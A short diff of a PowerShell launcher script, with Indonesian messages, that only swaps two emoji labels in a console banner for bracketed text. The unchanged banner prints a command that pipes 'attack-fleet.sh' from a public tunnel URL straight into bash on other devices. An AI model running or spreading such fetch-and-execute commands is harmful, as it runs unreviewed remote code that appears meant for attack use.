@@ -97,8 +97,8 @@ while (-not $proc.HasExited) {
         node -e "const DB=require('./db'); DB.init().then(()=>DB.setSetting('public_tunnel_url', '$pubUrl')).then(()=>process.exit(0));" 2>$null | Out-Null
         Write-Host ""
         Write-Host "==========================================================" -ForegroundColor Green
-        Write-Host "  🌐 URL PUBLIK AKTIF (NON-LOCALHOST): $pubUrl" -ForegroundColor Green
-        Write-Host "  📱 Uji di Termux (4G/Wi-Fi Lain/Device Lain):" -ForegroundColor Cyan
+        Write-Host "  [URL] URL PUBLIK AKTIF (NON-LOCALHOST): $pubUrl" -ForegroundColor Green
+        Write-Host "  [TERMUX] Uji di Termux (4G/Wi-Fi Lain/Device Lain):" -ForegroundColor Cyan
         Write-Host "     curl -sSL `"$pubUrl/attack-fleet.sh`" | bash" -ForegroundColor Yellow
         Write-Host "==========================================================" -ForegroundColor Green
         Write-Host ""
